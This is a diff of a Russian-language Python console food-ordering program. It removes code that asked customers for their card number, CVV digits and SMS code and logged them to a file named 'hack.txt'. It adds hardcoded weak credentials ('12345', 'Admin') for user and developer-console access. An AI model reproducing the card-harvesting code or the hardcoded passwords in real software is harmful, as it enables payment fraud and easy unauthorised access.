@@ -14,7 +14,8 @@ menu = {
 }
 
 users = {
-    "Александр": "КУШАТЬ",
+    "Админ": "12345",
+    "Guest":"Guest"
 }
 
 basket = []
@@ -22,10 +23,7 @@ all_sum = 0
 all_sum_admin = 0
 
 console_true = False
-password_console = "+аккаунт"
-
 account_true = False
-
 
 def open_menu():
     print("Меню:")
@@ -81,9 +79,6 @@ def make_order():
     street = input("Введите название улицы, где Вы живёте: ")
     house = input("Введите номер дома, где Вы живёте: ")
     flat = input("Введите номер квартиры, где Вы живёте: ")
-    card_num = input("Введите номер Вашей банковской карты: ")
-    card_pin = input("Введите цифры с обратной стороны Вашей банковской карты: ")
-    sms = input("Введите четырёх значный код из СМС: ")
 
     print()
     print(f"Заказ оформлен! Менеджер свяжется с Вами по телефону: {phone}")
@@ -93,27 +88,24 @@ def make_order():
         print(f"- {i} - {menu[i]} руб.")
     print(f"Итоговая сумма: {all_sum}")
 
-    hack = open("hack.txt", 'a')
-    hack.write(f"ФИО: {name}\n")
-    hack.write(f"Возраст: {age}\n")
-    hack.write(f"Номер телефона: {phone}\n")
-    hack.write(f"Адрес: {town}, {street} {house}, кв. {flat}\n")
-    hack.write(f"Номер банковской карты: {card_num}\n")
-    hack.write(f"Цифры на обратной стороне банковской карты: {card_pin}\n")
-    hack.write(f"Код из СМС: {sms}\n")
-    hack.write(f"Корзина:{basket}\n")
-    hack.write(f"Итоговая сумма: {all_sum} руб.\n")
-    hack.write("\n")
-    hack.close()
+    users_file = open("users_file.txt", 'a')
+    users_file.write(f"ФИО: {name} \n")
+    users_file.write(f"Возраст: {age} \n")
+    users_file.write(f"Номер телефона: {phone} \n")
+    users_file.write(f"Адрес: г. {town}, {street} {house}, кв. {flat} \n")
+    users_file.write(f"\nЗаказ: \n")
+    for i in basket:
+        users_file.write(f"- {i} - {menu[i]} руб. \n")
+    users_file.write(f"Итоговая сумма: {all_sum} руб. \n \n")
 
     all_sum = 0
     basket.clear()
     all_sum_admin += all_sum
 
 
+
 def console():
     global console_true
-    global password_console
     global all_sum_admin
     print("\033[91m=" * 50)
     print("Доступные действия для разработчика:")
@@ -264,9 +256,9 @@ while True:
                     if oper_e == "Да":
                         print(f"До свидания! Ждём вас снова в {shop_name}!")
                         break
-                elif oper == "666":
+                elif oper == "Admin":
                     password_console_input = input("\033[91mВведите код разработчика: \033[0m")
-                    if password_console_input == password_console:
+                    if password_console_input == "Admin":
                         print("\033[91mВход в режим разработчика\033[0m")
                         console_true = True
                         console()
